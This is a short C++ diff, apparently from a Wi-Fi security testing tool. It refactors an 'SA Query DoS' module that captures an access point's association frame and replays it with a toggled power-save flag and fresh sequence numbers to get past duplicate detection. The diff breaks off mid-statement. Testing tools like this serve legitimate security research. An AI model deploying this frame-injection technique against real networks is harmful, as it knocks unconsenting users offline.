@@ -25,8 +25,8 @@ frame_raw_t capture_assoc_frame(RunStatus &rs, const seconds timeout) {
 	frame_raw_t result;
 	sock.recv_loop(steady_clock::now() + timeout, [&](MonitorSocket::RecvResult r) -> bool {
 		const uint16_t rt_len = radiotap::get_rt_len(r.raw);
-		if(!rt_len || r.raw.size() < rt_len + dot11::MGMT_HDR_SIZE) return false;
-		const auto *addr1 = r.raw.data() + rt_len + dot11::ADDR1_OFFSET;
+		if(!rt_len || r.raw.size() < rt_len + sizeof(dot11::MgmtHdr)) return false;
+		const auto *addr1 = r.raw.data() + rt_len + offsetof(dot11::MgmtHdr, addr1);
 		if(!equal(ap_mac.begin(), ap_mac.end(), addr1)) return false;
 		result = std::move(r.raw);
 		return true;
@@ -74,15 +74,15 @@ void send_assoc(RunStatus &rs, const frame_raw_t &tmpl, const bool power_save) {
 	const MonitorSocket sock(attacker->get(SK::iface), attacker[SK::netns]);
 	auto frame = tmpl;
 	const uint16_t rt_len = radiotap::get_rt_len(frame);
-	if(!rt_len || frame.size() < rt_len + dot11::MGMT_HDR_SIZE)
+	if(!rt_len || frame.size() < rt_len + sizeof(dot11::MgmtHdr))
 		throw run_err("SA Query DoS: captured frame has no valid radiotap/802.11 header");
 	// power management flag
-	const size_t fc1 = rt_len + dot11::FC1_OFFSET;
+	const size_t fc1 = rt_len + offsetof(dot11::MgmtHdr, fc) + 1;
 	if(power_save) frame[fc1] |= dot11::FC1_PWR_MGMT;
 	else frame[fc1] &= static_cast<uint8_t>(~dot11::FC1_PWR_MGMT);
 	// fresh sequence number to prevent AP duplicate detection
 	static uint16_t seq_bump = 0;
-	const size_t seq_off = rt_len + dot11::SEQCTL_OFFSET;
+	const size_t seq_off = rt_len + offsetof(dot11::MgmtHdr, seq_ctl);
 	const auto sc = static_cast<uint16_t>(frame[seq_off] | (frame[seq_off + 1] << 8));
 	const uint16_t frag = sc & dot11::SEQCTL_FRAG_MASK;
 	const auto seq =
